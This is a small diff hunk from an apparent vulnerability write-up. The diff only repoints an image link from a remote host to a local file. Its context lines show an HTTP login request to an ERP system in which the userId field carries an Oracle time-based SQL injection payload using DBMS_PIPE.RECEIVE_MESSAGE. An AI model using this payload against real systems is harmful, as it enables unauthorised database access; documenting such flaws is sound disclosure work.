@@ -30,4 +30,4 @@ Connection: close
 &accountCode=ERP%E7%B3%BB%E7%BB%9F&accountCodeValue=0001&datasource=design&corpCode=&maxWindow=0&compressStream=1&corpName=&workdate=123-09-22&userId=11' AND 1129=DBMS_PIPE.RECEIVE_MESSAGE(CHR(106)||CHR(121)||CHR(69)||CHR(110),5) AND 'Fjnc'='Fjnc&password=11&&pageUniqueId=328c7f3e-aea1-4bcf-bd91-05e0d2804719&pageId=login&isAjax=1
 ```
 
-![image-20240525131651949](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405251316035.png)
+![image-20240525131651949](images/VLQl0202405251316035.png)
